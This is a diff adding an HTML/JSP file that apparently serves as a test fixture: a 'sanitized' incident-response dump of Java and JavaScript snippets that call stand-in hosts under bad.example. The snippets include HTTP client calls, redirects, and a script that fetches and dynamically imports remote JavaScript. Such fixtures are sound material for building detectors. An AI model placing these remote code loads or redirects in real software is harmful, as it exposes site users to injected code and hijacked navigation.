@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Sanitized IR: Spring / Java mall remote I/O leftovers</title>
+  <!-- application.yml / BOOT-INF style dump cues -->
+  <!-- springframework RestTemplate WebClient OkHttp Feign DispatcherServlet -->
+</head>
+<body>
+<%
+// Sanitized Java controller leftovers from compromised mall IR dump
+RestTemplate rest = new RestTemplate();
+rest.getForObject("https://spring-rt-get.bad.example/api/config", String.class);
+rest.exchange("https://spring-rt-ex.bad.example/v1/order", HttpMethod.GET, null, String.class);
+
+WebClient client = WebClient.create("https://spring-wc-create.bad.example/");
+webClient.get().uri("https://spring-wc-uri.bad.example/pdp").retrieve();
+
+OkHttpClient ok = new OkHttpClient();
+new Request.Builder().url("https://spring-okhttp.bad.example/sku").build();
+
+@FeignClient(name = "inventory", url = "https://spring-feign.bad.example")
+interface InventoryClient {}
+
+HttpRequest req = HttpRequest.newBuilder()
+    .uri(URI.create("https://spring-httpclient.bad.example/cart"))
+    .build();
+
+return "redirect:https://spring-mav.bad.example/promo";
+response.sendRedirect("https://spring-sendredir.bad.example/out");
+response.setHeader("Location", "https://spring-location.bad.example/jump");
+%>
+<script>
+// SPA mall chunk loader leftover
+fetch("https://spring-fetch.bad.example/chunk.js");
+import("https://spring-import.bad.example/remote.js");
+</script>
+</body>
+</html>
